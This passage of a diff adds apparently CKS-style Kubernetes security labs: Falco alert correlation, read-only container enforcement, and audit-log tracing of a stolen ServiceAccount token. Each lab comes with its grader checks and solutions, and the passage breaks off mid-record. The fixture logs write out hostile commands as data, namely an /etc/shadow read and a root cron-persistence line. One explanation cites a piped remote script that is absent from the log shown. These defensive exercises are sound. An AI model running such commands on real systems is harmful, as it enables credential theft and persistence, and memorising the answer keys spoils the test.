+    "summary": "Correlate Falco JSON alerts to find the pod that stole credentials and planted persistence.",
+    "scenario": "Falco's JSON log from last night is in `/var/log/falco/events.log`. Somewhere in it, a single pod **read `/etc/shadow`** and then **wrote a file below `/etc/cron.d`**. Other alerts in the log come from known jobs.\n\n1. Write that pod as `namespace/pod` to `/root/incident/pod.txt`.\n2. Write the full path of the file it planted to `/root/incident/file.txt`.\n3. Delete the pod.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: ops\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: data\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: web\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: backup\n  namespace: ops\n  labels:\n    app: backup\nspec:\n  containers:\n  - name: app\n    image: busybox:1.36\n    command: [\"sleep\", \"infinity\"]\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: etl-scheduler\n  namespace: data\n  labels:\n    app: etl-scheduler\nspec:\n  containers:\n  - name: app\n    image: python:3.12-slim\n    command: [\"sleep\", \"infinity\"]\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: etl-runner\n  namespace: data\n  labels:\n    app: etl-runner\nspec:\n  containers:\n  - name: app\n    image: python:3.12-slim\n    command: [\"sleep\", \"infinity\"]\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: frontend\n  namespace: web\n  labels:\n    app: frontend\nspec:\n  containers:\n  - name: app\n    image: nginx:1.27\n"
+      ],
+      "files": [
+        {
+          "path": "/var/log/falco/events.log",
+          "content": "{\"hostname\":\"controlplane\",\"output\":\"02:00:01.104233871: Warning Sensitive file opened for reading by non-trusted program (file=/etc/shadow process=tar command=tar -czf /backup/etc.tgz /etc/shadow /etc/passwd container_id=fabe863cf536 image=busybox k8s_ns=ops k8s_pod=backup)\",\"output_fields\":{\"fd.name\":\"/etc/shadow\",\"proc.name\":\"tar\",\"proc.cmdline\":\"tar -czf /backup/etc.tgz /etc/shadow /etc/passwd\",\"container.id\":\"fabe863cf536\",\"container.image.repository\":\"busybox\",\"k8s.ns.name\":\"ops\",\"k8s.pod.name\":\"backup\"},\"priority\":\"Warning\",\"rule\":\"Read sensitive file untrusted\",\"source\":\"syscall\",\"tags\":[\"maturity_stable\",\"host\",\"container\",\"filesystem\",\"mitre_credential_access\",\"T1555\"],\"time\":\"2026-01-14T02:00:01.104233871Z\"}\n{\"hostname\":\"controlplane\",\"output\":\"02:30:00.512004112: Error File below /etc opened for writing (file=/etc/cron.d/etl process=python3 command=python3 /app/schedule.py container_id=241f41093cc5 image=python k8s_ns=data k8s_pod=etl-scheduler)\",\"output_fields\":{\"fd.name\":\"/etc/cron.d/etl\",\"proc.name\":\"python3\",\"proc.cmdline\":\"python3 /app/schedule.py\",\"container.id\":\"241f41093cc5\",\"container.image.repository\":\"python\",\"k8s.ns.name\":\"data\",\"k8s.pod.name\":\"etl-scheduler\"},\"priority\":\"Error\",\"rule\":\"Write below etc\",\"source\":\"syscall\",\"tags\":[\"maturity_incubating\",\"host\",\"container\",\"filesystem\",\"mitre_persistence\",\"T1098\"],\"time\":\"2026-01-14T02:30:00.512004112Z\"}\n{\"hostname\":\"controlplane\",\"output\":\"03:14:07.093317265: Warning Sensitive file opened for reading by non-trusted program (file=/etc/shadow process=cat command=cat /etc/shadow container_id=754857a15b61 image=python k8s_ns=data k8s_pod=etl-runner)\",\"output_fields\":{\"fd.name\":\"/etc/shadow\",\"proc.name\":\"cat\",\"proc.cmdline\":\"cat /etc/shadow\",\"container.id\":\"754857a15b61\",\"container.image.repository\":\"python\",\"k8s.ns.name\":\"data\",\"k8s.pod.name\":\"etl-runner\"},\"priority\":\"Warning\",\"rule\":\"Read sensitive file untrusted\",\"source\":\"syscall\",\"tags\":[\"maturity_stable\",\"host\",\"container\",\"filesystem\",\"mitre_credential_access\",\"T1555\"],\"time\":\"2026-01-14T03:14:07.093317265Z\"}\n{\"hostname\":\"controlplane\",\"output\":\"03:14:09.401177830: Error File below /etc opened for writing (file=/etc/cron.d/sync process=sh command=sh -c echo '*/5 * * * * root /tmp/.s/u.sh' > /etc/cron.d/sync container_id=754857a15b61 image=python k8s_ns=data k8s_pod=etl-runner)\",\"output_fields\":{\"fd.name\":\"/etc/cron.d/sync\",\"proc.name\":\"sh\",\"proc.cmdline\":\"sh -c echo '*/5 * * * * root /tmp/.s/u.sh' > /etc/cron.d/sync\",\"container.id\":\"754857a15b61\",\"container.image.repository\":\"python\",\"k8s.ns.name\":\"data\",\"k8s.pod.name\":\"etl-runner\"},\"priority\":\"Error\",\"rule\":\"Write below etc\",\"source\":\"syscall\",\"tags\":[\"maturity_incubating\",\"host\",\"container\",\"filesystem\",\"mitre_persistence\",\"T1098\"],\"time\":\"2026-01-14T03:14:09.401177830Z\"}\n{\"hostname\":\"controlplane\",\"output\":\"08:55:41.220931804: Notice A shell was spawned in a container with an attached terminal (evt_type=execve user=root user_uid=0 process=bash proc_exepath=/bin/bash parent=runc command=bash terminal=34816 container_id=2ef37781d515 container_name=app image=nginx k8s_ns=web k8s_pod=frontend)\",\"output_fields\":{\"evt.type\":\"execve\",\"user.name\":\"root\",\"user.uid\":0,\"proc.name\":\"bash\",\"proc.exepath\":\"/bin/bash\",\"proc.pname\":\"runc\",\"proc.cmdline\":\"bash\",\"proc.tty\":34816,\"container.id\":\"2ef37781d515\",\"container.name\":\"app\",\"container.image.repository\":\"nginx\",\"k8s.ns.name\":\"web\",\"k8s.pod.name\":\"frontend\"},\"priority\":\"Notice\",\"rule\":\"Terminal shell in container\",\"source\":\"syscall\",\"tags\":[\"maturity_stable\",\"container\",\"shell\",\"mitre_execution\",\"T1059\"],\"time\":\"2026-01-14T08:55:41.220931804Z\"}\n{\"hostname\":\"controlplane\",\"output\":\"08:56:12.887120511: Error File below /etc opened for writing (file=/etc/nginx/conf.d/default.conf process=vi command=vi /etc/nginx/conf.d/default.conf container_id=2ef37781d515 image=nginx k8s_ns=web k8s_pod=frontend)\",\"output_fields\":{\"fd.name\":\"/etc/nginx/conf.d/default.conf\",\"proc.name\":\"vi\",\"proc.cmdline\":\"vi /etc/nginx/conf.d/default.conf\",\"container.id\":\"2ef37781d515\",\"container.image.repository\":\"nginx\",\"k8s.ns.name\":\"web\",\"k8s.pod.name\":\"frontend\"},\"priority\":\"Error\",\"rule\":\"Write below etc\",\"source\":\"syscall\",\"tags\":[\"maturity_incubating\",\"host\",\"container\",\"filesystem\",\"mitre_persistence\",\"T1098\"],\"time\":\"2026-01-14T08:56:12.887120511Z\"}\n{\"hostname\":\"controlplane\",\"output\":\"02:00:01.104233871: Warning Sensitive file opened for reading by non-trusted program (file=/etc/shadow process=tar command=tar -czf /backup/etc.tgz /etc/shadow /etc/passwd container_id=fabe863cf536 image=busybox k8s_ns=ops k8s_pod=backup)\",\"output_fields\":{\"fd.name\":\"/etc/shadow\",\"proc.name\":\"tar\",\"proc.cmdline\":\"tar -czf /backup/etc.tgz /etc/shadow /etc/passwd\",\"container.id\":\"fabe863cf536\",\"container.image.repository\":\"busybox\",\"k8s.ns.name\":\"ops\",\"k8s.pod.name\":\"backup\"},\"priority\":\"Warning\",\"rule\":\"Read sensitive file untrusted\",\"source\":\"syscall\",\"tags\":[\"maturity_stable\",\"host\",\"container\",\"filesystem\",\"mitre_credential_access\",\"T1555\"],\"time\":\"2026-01-15T02:00:01.104233871Z\"}\n"
+        },
+        {
+          "path": "/root/incident/",
+          "content": ""
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The attacker pod and planted file are identified",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/incident/pod.txt",
+            "matches": "^\\s*data/etl-runner\\s*$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "cat /root/incident/file.txt",
+            "matches": "^\\s*/etc/cron\\.d/sync\\s*$"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The pod is removed and the known jobs keep running",
+        "checks": [
+          {
+            "type": "resourceExists",
+            "kind": "Pod",
+            "name": "etl-runner",
+            "namespace": "data",
+            "negate": true
+          },
+          {
+            "type": "resourceExists",
+            "kind": "Pod",
+            "name": "etl-scheduler",
+            "namespace": "data"
+          },
+          {
+            "type": "resourceExists",
+            "kind": "Pod",
+            "name": "backup",
+            "namespace": "ops"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "Each line is JSON. `jq -r '[.rule, .output_fields[\"k8s.ns.name\"], .output_fields[\"k8s.pod.name\"], .output_fields[\"fd.name\"]] | @tsv' /var/log/falco/events.log` gives a table.",
+        "cost": 10
+      },
+      {
+        "text": "Two pods read `/etc/shadow` and two wrote below `/etc/cron.d`; only one did both.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "jq -r '[.time, .rule, .output_fields[\"k8s.ns.name\"] + \"/\" + .output_fields[\"k8s.pod.name\"], .output_fields[\"fd.name\"]] | @tsv' /var/log/falco/events.log",
+      "jq -r 'select(.output_fields[\"fd.name\"] == \"/etc/shadow\") | .output_fields[\"k8s.ns.name\"] + \"/\" + .output_fields[\"k8s.pod.name\"]' /var/log/falco/events.log | sort -u",
+      "jq -r 'select(.output_fields[\"fd.name\"] | startswith(\"/etc/cron.d/\")) | .output_fields[\"k8s.ns.name\"] + \"/\" + .output_fields[\"k8s.pod.name\"] + \" \" + .output_fields[\"fd.name\"]' /var/log/falco/events.log",
+      "echo data/etl-runner > /root/incident/pod.txt",
+      "echo /etc/cron.d/sync > /root/incident/file.txt",
+      "kubectl delete pod etl-runner -n data"
+    ],
+    "explanation": "Single alerts are often explainable: backups read `/etc/shadow`, schedulers write cron files. The *sequence* in one container is what tells the story: a remote script piped to `sh`, a credential read seconds later, then a cron entry for persistence.\n\nJSON output makes this correlation a `jq` one-liner instead of a regex hunt. `container_id` and `k8s.pod.name` let you join Falco alerts with `crictl`, the audit log and the pod's own logs. Preserve evidence before deleting a compromised pod if you can (`kubectl logs`, `crictl inspect`, a copy of the writable layer).",
+    "references": [
+      "https://falco.org/docs/concepts/outputs/formatting/",
+      "https://kubernetes.io/docs/tasks/debug/debug-cluster/crictl/"
+    ]
+  },
+  {
+    "id": "lab-177",
+    "number": 177,
+    "title": "Enforce Immutable Containers",
+    "domain": 6,
+    "difficulty": "hard",
+    "xp": 350,
+    "timeLimitMinutes": 25,
+    "tags": [
+      "immutability",
+      "validatingadmissionpolicy",
+      "admission",
+      "runtime-security"
+    ],
+    "summary": "Require read-only root filesystems in labelled namespaces and migrate an nginx workload without breaking it.",
+    "scenario": "Namespaces labelled `immutable=true` must only run containers whose root filesystem is read-only.\n\n1. Create a `ValidatingAdmissionPolicy` and binding, both named `immutable-containers`, that **deny** pods in those namespaces unless every container sets `securityContext.readOnlyRootFilesystem: true`. Message: `containers must set securityContext.readOnlyRootFilesystem: true`.\n2. Namespace `shop` is labelled already. Migrate Deployment `web` (nginx) to a read-only root filesystem. nginx needs writable `/var/cache/nginx` and `/var/run`: give it `emptyDir` volumes there. The Deployment must be ready.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n  labels:\n    immutable: \"true\"\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: dev\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: web\n  namespace: shop\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: web\n  template:\n    metadata:\n      labels:\n        app: web\n    spec:\n      containers:\n      - name: web\n        image: nginx:1.27-alpine\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "Mutable pods are denied in immutable namespaces",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "ValidatingAdmissionPolicyBinding",
+            "name": "immutable-containers",
+            "query": "spec.validationActions[0]",
+            "equals": "Deny"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl run t1 -n shop --image=nginx:1.27-alpine",
+            "contains": "containers must set securityContext.readOnlyRootFilesystem: true"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl delete pod t2 -n shop --ignore-not-found >/dev/null; kubectl run t2 -n shop --image=busybox:1.36 --overrides='{\"spec\":{\"containers\":[{\"name\":\"t2\",\"image\":\"busybox:1.36\",\"command\":[\"sleep\",\"infinity\"],\"securityContext\":{\"readOnlyRootFilesystem\":true}}]}}'",
+            "contains": "pod/t2 created"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl delete pod t3 -n dev --ignore-not-found >/dev/null; kubectl run t3 -n dev --image=nginx:1.27-alpine",
+            "contains": "pod/t3 created"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "web runs with a read-only root filesystem",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "web",
+            "query": "spec.template.spec.containers[0].securityContext.readOnlyRootFilesystem",
+            "namespace": "shop",
+            "equals": true
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "web",
+            "query": "status.readyReplicas",
+            "namespace": "shop",
+            "equals": 1
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec deploy/web -n shop -- touch /usr/share/nginx/html/pwned",
+            "contains": "Read-only file system"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "In CEL, `has()` guards optional fields: `object.spec.containers.all(c, has(c.securityContext) && has(c.securityContext.readOnlyRootFilesystem) && c.securityContext.readOnlyRootFilesystem == true)`.",
+        "cost": 10
+      },
+      {
+        "text": "Bind with `matchResources.namespaceSelector.matchLabels: {immutable: \"true\"}`.",
+        "cost": 5
+      },
+      {
+        "text": "If the new pods crash, `kubectl logs` shows which path nginx could not write. Mount `emptyDir` volumes on those paths.",
+        "cost": 10
+      }
+    ],
+    "solution": [
+      "cat <<'EOF' > /root/immutable.yaml\napiVersion: admissionregistration.k8s.io/v1\nkind: ValidatingAdmissionPolicy\nmetadata:\n  name: immutable-containers\nspec:\n  failurePolicy: Fail\n  matchConstraints:\n    resourceRules:\n    - apiGroups: [\"\"]\n      apiVersions: [\"v1\"]\n      operations: [\"CREATE\", \"UPDATE\"]\n      resources: [\"pods\"]\n  validations:\n  - expression: \"object.spec.containers.all(c, has(c.securityContext) && has(c.securityContext.readOnlyRootFilesystem) && c.securityContext.readOnlyRootFilesystem == true)\"\n    message: \"containers must set securityContext.readOnlyRootFilesystem: true\"\n---\napiVersion: admissionregistration.k8s.io/v1\nkind: ValidatingAdmissionPolicyBinding\nmetadata:\n  name: immutable-containers\nspec:\n  policyName: immutable-containers\n  validationActions: [\"Deny\"]\n  matchResources:\n    namespaceSelector:\n      matchLabels:\n        immutable: \"true\"\nEOF",
+      "kubectl apply -f /root/immutable.yaml",
+      "kubectl get deploy web -n shop -o yaml > /root/web.yaml",
+      "cat <<'EOF' > /root/web.yaml\napiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: web\n  namespace: shop\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: web\n  template:\n    metadata:\n      labels:\n        app: web\n    spec:\n      containers:\n      - name: web\n        image: nginx:1.27-alpine\n        securityContext:\n          readOnlyRootFilesystem: true\n        volumeMounts:\n        - name: cache\n          mountPath: /var/cache/nginx\n        - name: run\n          mountPath: /var/run\n      volumes:\n      - name: cache\n        emptyDir: {}\n      - name: run\n        emptyDir: {}\nEOF",
+      "kubectl apply -f /root/web.yaml",
+      "kubectl rollout status deploy/web -n shop",
+      "kubectl exec deploy/web -n shop -- touch /usr/share/nginx/html/pwned"
+    ],
+    "explanation": "An immutable container cannot be changed after it starts: no dropped binaries, no edited configuration, no persistence in the image layer. `readOnlyRootFilesystem: true` enforces it in the kernel; writable `emptyDir` volumes cover the few paths the application genuinely needs, and they disappear with the pod.\n\nAdmission policy makes immutability the default rather than a recommendation. Rolling it out per namespace with a label lets teams migrate one at a time, and existing pods keep running until their next rollout, which is when the policy is checked.",
+    "references": [
+      "https://kubernetes.io/docs/tasks/configure-pod-container/security-context/",
+      "https://kubernetes.io/docs/reference/access-authn-authz/validating-admission-policy/"
+    ]
+  },
+  {
+    "id": "lab-178",
+    "number": 178,
+    "title": "Trace a Token Theft Through the Audit Log",
+    "domain": 6,
+    "difficulty": "hard",
+    "xp": 350,
+    "timeLimitMinutes": 25,
+    "tags": [
+      "audit-analysis",
+      "forensics",
+      "rbac",
+      "incident-response"
+    ],
+    "summary": "Follow an attacker from an exec session to a stolen ServiceAccount token, then cut both paths.",
+    "scenario": "Last night someone listed Secrets across namespaces using the ServiceAccount `payments/billing`. The audit log is at `/var/log/kubernetes/audit/audit.log` (JSON lines).\n\n1. The token was used from inside a pod after a human opened an exec session into it. Write that user's name to `/root/incident/user.txt` and the pod's name to `/root/incident/pod.txt`.\n2. Remove that user's ability to exec into pods in `payments` by deleting the RoleBinding that grants it. Do not change other users' access.\n3. `billing` only needs to `get` the Secret `billing-db` in `payments`. Replace its cluster-wide access with a Role and RoleBinding, both named `billing-db`, that allow exactly that.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: payments\n",
+        "apiVersion: v1\nkind: ServiceAccount\nmetadata:\n  name: billing\n  namespace: payments\n",
+        "apiVersion: rbac.authorization.k8s.io/v1\nkind: Role\nmetadata:\n  name: pod-debugger\n  namespace: payments\nrules:\n- apiGroups: [\"\"]\n  resources: [\"pods\", \"pods/log\"]\n  verbs: [\"get\", \"list\"]\n- apiGroups: [\"\"]\n  resources: [\"pods/exec\"]\n  verbs: [\"create\"]\n",
+        "apiVersion: rbac.authorization.k8s.io/v1\nkind: RoleBinding\nmetadata:\n  name: sam-debug\n  namespace: payments\nroleRef:\n  apiGroup: rbac.authorization.k8s.io\n  kind: Role\n  name: pod-debugger\nsubjects:\n- kind: User\n  apiGroup: rbac.authorization.k8s.io\n  name: sam\n",
+        "apiVersion: rbac.authorization.k8s.io/v1\nkind: RoleBinding\nmetadata:\n  name: lena-view\n  namespace: payments\nroleRef:\n  apiGroup: rbac.authorization.k8s.io\n  kind: ClusterRole\n  name: view\nsubjects:\n- kind: User\n  apiGroup: rbac.authorization.k8s.io\n  name: lena\n",
+        "apiVersion: rbac.authorization.k8s.io/v1\nkind: ClusterRole\nmetadata:\n  name: secret-reader\nrules:\n- apiGroups: [\"\"]\n  resources: [\"secrets\"]\n  verbs: [\"get\", \"list\", \"watch\"]\n",
+        "apiVersion: rbac.authorization.k8s.io/v1\nkind: ClusterRoleBinding\nmetadata:\n  name: billing-secrets\nroleRef:\n  apiGroup: rbac.authorization.k8s.io\n  kind: ClusterRole\n  name: secret-reader\nsubjects:\n- kind: ServiceAccount\n  name: billing\n  namespace: payments\n"
+      ],
+      "files": [
+        {
+          "path": "/var/log/kubernetes/audit/audit.log",
+          "content": "{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0001-3c1b-4d2e-8f90-1a2b3c4d0001\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/payments/pods\",\"verb\":\"get\",\"user\":{\"username\":\"lena\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"10.0.4.31\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"payments\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T21:02:11.120000Z\",\"stageTimestamp\":\"2026-01-14T21:02:11.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0002-3c1b-4d2e-8f90-1a2b3c4d0002\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/payments/secrets/billing-db\",\"verb\":\"get\",\"user\":{\"username\":\"system:serviceaccount:payments:billing\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:payments\",\"system:authenticated\"],\"extra\":{\"authentication.kubernetes.io/pod-name\":[\"billing-6f9c8d7b5-q4m2x\"],\"authentication.kubernetes.io/pod-uid\":[\"2b8f6d1e-4c3a-4f8b-9e2d-7a6c5b4d3e21\"],\"authentication.kubernetes.io/node-name\":[\"controlplane\"]}},\"sourceIPs\":[\"10.244.0.23\"],\"userAgent\":\"billing/2.3\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"payments\",\"apiVersion\":\"v1\",\"name\":\"billing-db\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T21:15:00.120000Z\",\"stageTimestamp\":\"2026-01-14T21:15:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0003-3c1b-4d2e-8f90-1a2b3c4d0003\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/payments/pods/billing-6f9c8d7b5-q4m2x\",\"verb\":\"get\",\"user\":{\"username\":\"sam\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"10.0.4.58\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"payments\",\"apiVersion\":\"v1\",\"name\":\"billing-6f9c8d7b5-q4m2x\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T23:40:02.120000Z\",\"stageTimestamp\":\"2026-01-14T23:40:02.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0004-3c1b-4d2e-8f90-1a2b3c4d0004\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/payments/pods/billing-6f9c8d7b5-q4m2x/exec?command=sh&container=billing&stdin=true&stdout=true&tty=true\",\"verb\":\"create\",\"user\":{\"username\":\"sam\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"10.0.4.58\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"payments\",\"apiVersion\":\"v1\",\"name\":\"billing-6f9c8d7b5-q4m2x\",\"subresource\":\"exec\"},\"responseStatus\":{\"metadata\":{},\"code\":101},\"requestReceivedTimestamp\":\"2026-01-14T23:40:09.120000Z\",\"stageTimestamp\":\"2026-01-14T23:40:09.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0005-3c1b-4d2e-8f90-1a2b3c4d0005\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/payments/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:payments:billing\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:payments\",\"system:authenticated\"],\"extra\":{\"authentication.kubernetes.io/pod-name\":[\"billing-6f9c8d7b5-q4m2x\"],\"authentication.kubernetes.io/pod-uid\":[\"2b8f6d1e-4c3a-4f8b-9e2d-7a6c5b4d3e21\"],\"authentication.kubernetes.io/node-name\":[\"controlplane\"]}},\"sourceIPs\":[\"10.244.0.23\"],\"userAgent\":\"curl/8.5.0\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"payments\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T23:41:30.120000Z\",\"stageTimestamp\":\"2026-01-14T23:41:30.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0006-3c1b-4d2e-8f90-1a2b3c4d0006\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/kube-system/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:payments:billing\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:payments\",\"system:authenticated\"],\"extra\":{\"authentication.kubernetes.io/pod-name\":[\"billing-6f9c8d7b5-q4m2x\"],\"authentication.kubernetes.io/pod-uid\":[\"2b8f6d1e-4c3a-4f8b-9e2d-7a6c5b4d3e21\"],\"authentication.kubernetes.io/node-name\":[\"controlplane\"]}},\"sourceIPs\":[\"10.244.0.23\"],\"userAgent\":\"curl/8.5.0\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"kube-system\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T23:41:52.120000Z\",\"stageTimestamp\":\"2026-01-14T23:41:52.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0007-3c1b-4d2e-8f90-1a2b3c4d0007\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/kube-system/secrets/bootstrap-token-abcdef\",\"verb\":\"get\",\"user\":{\"username\":\"system:serviceaccount:payments:billing\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:payments\",\"system:authenticated\"],\"extra\":{\"authentication.kubernetes.io/pod-name\":[\"billing-6f9c8d7b5-q4m2x\"],\"authentication.kubernetes.io/pod-uid\":[\"2b8f6d1e-4c3a-4f8b-9e2d-7a6c5b4d3e21\"],\"authentication.kubernetes.io/node-name\":[\"controlplane\"]}},\"sourceIPs\":[\"10.244.0.23\"],\"userAgent\":\"curl/8.5.0\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"kube-system\",\"apiVersion\":\"v1\",\"name\":\"bootstrap-token-abcdef\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T23:42:05.120000Z\",\"stageTimestamp\":\"2026-01-14T23:42:05.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0008-3c1b-4d2e-8f90-1a2b3c4d0008\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/payments/pods/billing-6f9c8d7b5-q4m2x/exec?command=sh&container=billing&stdin=true&stdout=true&tty=true\",\"verb\":\"create\",\"user\":{\"username\":\"lena\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"10.0.4.31\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"payments\",\"apiVersion\":\"v1\",\"name\":\"billing-6f9c8d7b5-q4m2x\",\"subresource\":\"exec\"},\"responseStatus\":{\"metadata\":{},\"code\":403},\"requestReceivedTimestamp\":\"2026-01-14T23:58:40.120000Z\",\"stageTimestamp\":\"2026-01-14T23:58:40.141000Z\"}\n",
+          "mode": "600"
+        },
+        {
+          "path": "/root/incident/",
+          "content": ""
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The user and pod are identified",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/incident/user.txt",
+            "matches": "^\\s*sam\\s*$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "cat /root/incident/pod.txt",
+            "matches": "^\\s*billing-6f9c8d7b5-q4m2x\\s*$"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "sam can no longer exec",
+        "checks": [
+          {
+            "type": "resourceExists",
+            "kind": "RoleBinding",
+            "name": "sam-debug",
+            "namespace": "payments",
+            "negate": true
+          },
+          {
+            "type": "rbacCan",
+            "as": "sam",
+            "verb": "create",
+            "resource": "pods/exec",
+            "expect": false,
+            "namespace": "payments"
+          },
+          {
+            "type": "rbacCan",
+            "as": "lena",
+            "verb": "list",
+            "resource": "pods",
+            "expect": true,
+            "namespace": "payments"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "billing reads only its own Secret",
+        "checks": [
+          {
+            "type": "rbacCan",
+            "as": "system:serviceaccount:payments:billing",
+            "verb": "get",
+            "resource": "secrets",
+            "expect": true,
+            "namespace": "payments",
+            "name": "billing-db"
+          },
+          {
+            "type": "rbacCan",
+            "as": "system:serviceaccount:payments:billing",
+            "verb": "list",
+            "resource": "secrets",
+            "expect": false,
+            "namespace": "payments"
+          },
+          {
+            "type": "rbacCan",
+            "as": "system:serviceaccount:payments:billing",
+            "verb": "get",
+            "resource": "secrets",
+            "expect": false,
+            "namespace": "kube-system",
+            "name": "bootstrap-token-abcdef"
+          },
+          {
+            "type": "resourceExists",
+            "kind": "ClusterRoleBinding",
+            "name": "billing-secrets",
+            "negate": true
+          },
+          {
+            "type": "resourceExists",
+            "kind": "RoleBinding",
+            "name": "billing-db",
+            "namespace": "payments"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`jq -c 'select(.objectRef.resource == \"secrets\" and .user.username == \"system:serviceaccount:payments:billing\") | [.verb, .objectRef.namespace, .user.extra]' audit.log`: bound tokens record the pod they were issued to in `user.extra`.",
+        "cost": 10
+      },
+      {
+        "text": "Then look for `pods/exec` into that pod: `select(.objectRef.subresource == \"exec\")`. A `101` response means the session was established; `403` was denied.",
+        "cost": 5
+      },
+      {
+        "text": "`kubectl get rolebinding,clusterrolebinding -A -o wide | grep -E 'sam|billing'` shows what to remove.",
+        "cost": 5
+      },
+      {
+        "text": "`kubectl create role billing-db -n payments --verb=get --resource=secrets --resource-name=billing-db` and a matching `rolebinding` for `--serviceaccount=payments:billing`.",
+        "cost": 5
+      }
+    ],
+    "solution": [
